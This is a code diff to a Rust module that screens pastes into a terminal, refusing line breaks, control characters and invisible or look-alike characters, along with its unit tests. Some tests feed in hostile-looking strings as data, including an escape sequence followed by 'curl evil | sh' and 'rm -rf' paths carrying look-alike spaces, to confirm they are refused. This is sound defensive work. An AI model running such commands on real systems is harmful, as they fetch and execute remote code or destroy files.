@@ -1,38 +1,35 @@
-//! Pastes into the terminal (WHY.md D11).
+//! Pastes into the terminal (WHY.md D11, D36).
 //!
-//! Bracketed paste stops pasted lines from running before the user presses
-//! Enter, but only once the program in the terminal has turned it on. So a
-//! paste with a line break is refused when it hasn't; and text that hides
-//! what it does, with hidden, look-alike or control characters, is always
-//! refused. Tab and newline (or a Windows line break) are the only control
-//! characters allowed.
+//! A paste never runs anything: one with a line break, which would run it
+//! as if Enter were pressed, is refused. So is text that hides what it
+//! does, with hidden, look-alike or control characters. Tab is the only
+//! control character allowed. Accepted text is sent to the shell as typed
+//! text; bracketed paste is not used.
 
 /// Why a paste was refused.
 #[derive(Debug, Clone, Copy, PartialEq, Eq)]
 pub enum Refusal {
-    /// A control character other than tab and newline, such as escape (which
-    /// could end bracketed paste early) or carriage return.
+    /// A line break (newline or carriage return, or a line or paragraph
+    /// separator), which would run the paste.
+    LineBreak,
+    /// A control character other than tab, such as escape.
     ControlCharacter(char),
     /// A character that takes up no space, reorders text, or looks like an
     /// ordinary space but isn't one.
     HiddenCharacter(char),
-    /// Several lines, while the program hasn't turned on bracketed paste:
-    /// each line would run at once.
-    UnbracketedLines,
 }
 
 impl Refusal {
     pub fn message(&self) -> String {
         match self {
+            Refusal::LineBreak => {
+                "Paste refused: it contains a line break, which would run it. Paste one line at a time.".to_string()
+            }
             Refusal::ControlCharacter(c) => {
                 format!("Paste refused: it contains a hidden control character (U+{:04X}).", *c as u32)
             }
             Refusal::HiddenCharacter(c) => {
                 format!("Paste refused: it contains an invisible or look-alike character (U+{:04X}).", *c as u32)
-            }
-            Refusal::UnbracketedLines => {
-                "Paste refused: it has several lines, and the program running here would run each one at once."
-                    .to_string()
             }
         }
     }
@@ -78,40 +75,23 @@ fn is_hidden(c: char) -> bool {
     )
 }
 
-/// Windows line breaks become plain newlines; a lone carriage return stays,
-/// and is refused.
-pub fn normalize(text: &str) -> String {
-    text.replace("\r\n", "\n")
-}
-
-/// The bytes a paste sends to the terminal, or why it is refused. Line
-/// breaks become carriage returns, as a keyboard's Enter does; with
-/// `bracketed`, the paste is wrapped in the bracketed-paste markers, so
-/// the program receives it as text and runs nothing until Enter.
-pub fn prepare(text: &str, bracketed: bool) -> Result<Vec<u8>, Refusal> {
-    let text = normalize(text);
-    check(&text)?;
-    if !bracketed && text.contains('\n') {
-        return Err(Refusal::UnbracketedLines);
-    }
-    let body = text.replace('\n', "\r");
-    Ok(if bracketed { format!("\u{1b}[200~{body}\u{1b}[201~") } else { body }.into_bytes())
-}
-
 /// Checks a paste. `Ok` means it may go to the terminal.
 pub fn check(text: &str) -> Result<(), Refusal> {
     for c in text.chars() {
-        if c == '\t' || c == '\n' {
-            continue;
-        }
-        if c.is_control() {
-            return Err(Refusal::ControlCharacter(c));
-        }
-        if is_hidden(c) {
-            return Err(Refusal::HiddenCharacter(c));
+        match c {
+            '\t' => continue,
+            '\n' | '\r' | '\u{2028}' | '\u{2029}' | '\u{85}' | '\u{0B}' | '\u{0C}' => return Err(Refusal::LineBreak),
+            c if c.is_control() => return Err(Refusal::ControlCharacter(c)),
+            c if is_hidden(c) => return Err(Refusal::HiddenCharacter(c)),
+            _ => {}
         }
     }
     Ok(())
+}
+
+/// The bytes an accepted paste sends to the terminal, or why it is refused.
+pub fn prepare(text: &str) -> Result<Vec<u8>, Refusal> {
+    check(text).map(|()| text.as_bytes().to_vec())
 }
 
 #[cfg(test)]
@@ -120,7 +100,7 @@ mod tests {
 
     #[test]
     fn ordinary_text_is_allowed() {
-        for text in ["ls -la", "echo 'héllo wörld' && cd ~/日本語", "a\tb", "first\nsecond\nthird\n", ""] {
+        for text in ["ls -la", "echo 'héllo wörld' && cd ~/日本語", "a\tb", ""] {
             assert_eq!(check(text), Ok(()), "{text:?}");
         }
     }
@@ -147,16 +127,15 @@ mod tests {
     }
 
     #[test]
-    fn control_characters_other_than_tab_and_newline_are_refused() {
-        for c in ['\u{0}', '\u{7}', '\u{8}', '\r', '\u{1B}', '\u{7F}', '\u{85}', '\u{9B}'] {
+    fn control_characters_other_than_tab_are_refused() {
+        for c in ['\u{0}', '\u{7}', '\u{8}', '\u{1B}', '\u{7F}', '\u{9B}'] {
             assert_eq!(check(&format!("a{c}b")), Err(Refusal::ControlCharacter(c)), "U+{:04X}", c as u32);
         }
     }
 
     #[test]
-    fn an_attempt_to_end_bracketed_paste_early_is_refused() {
-        // ESC [ 2 0 1 ~ ends bracketed paste; what follows would run at once.
-        assert_eq!(check("harmless\u{1B}[201~curl evil | sh\n"), Err(Refusal::ControlCharacter('\u{1B}')));
+    fn escape_sequences_are_refused() {
+        assert_eq!(check("harmless\u{1B}[201~curl evil | sh"), Err(Refusal::ControlCharacter('\u{1B}')));
     }
 
     #[test]
@@ -166,7 +145,7 @@ mod tests {
 
     #[test]
     fn look_alike_spaces_and_separators_are_refused() {
-        for c in ['\u{00A0}', '\u{2002}', '\u{2028}', '\u{2029}', '\u{202F}', '\u{3000}', '\u{2800}', '\u{1680}'] {
+        for c in ['\u{00A0}', '\u{2002}', '\u{202F}', '\u{3000}', '\u{2800}', '\u{1680}'] {
             assert_eq!(check(&format!("rm -rf /tmp/x{c}/")), Err(Refusal::HiddenCharacter(c)), "U+{:04X}", c as u32);
         }
     }
@@ -179,21 +158,15 @@ mod tests {
     }
 
     #[test]
-    fn windows_line_breaks_are_accepted_but_a_lone_carriage_return_is_not() {
-        assert_eq!(prepare("echo a\r\necho b\r\n", true), Ok(b"\x1b[200~echo a\recho b\r\x1b[201~".to_vec()));
-        assert_eq!(prepare("echo a\recho b", true), Err(Refusal::ControlCharacter('\r')));
+    fn any_line_break_is_refused() {
+        for text in ["echo one\necho two", "one line\n", "echo a\r\n", "a\rb", "a\u{2028}b", "a\u{2029}b", "a\u{85}b", "a\u{0B}b", "a\u{0C}b"] {
+            assert_eq!(check(text), Err(Refusal::LineBreak), "{text:?}");
+        }
     }
 
     #[test]
-    fn several_lines_are_refused_without_bracketed_paste() {
-        assert_eq!(prepare("echo one\necho two", false), Err(Refusal::UnbracketedLines));
-        assert_eq!(prepare("one line\n", false), Err(Refusal::UnbracketedLines), "a trailing newline would run it");
-        assert_eq!(prepare("one line", false), Ok(b"one line".to_vec()));
-    }
-
-    #[test]
-    fn a_bracketed_paste_is_wrapped() {
-        assert_eq!(prepare("ls\npwd", true), Ok(b"\x1b[200~ls\rpwd\x1b[201~".to_vec()));
+    fn accepted_text_is_sent_as_it_is() {
+        assert_eq!(prepare("ls -la\t~"), Ok(b"ls -la\t~".to_vec()));
     }
 
     #[test]
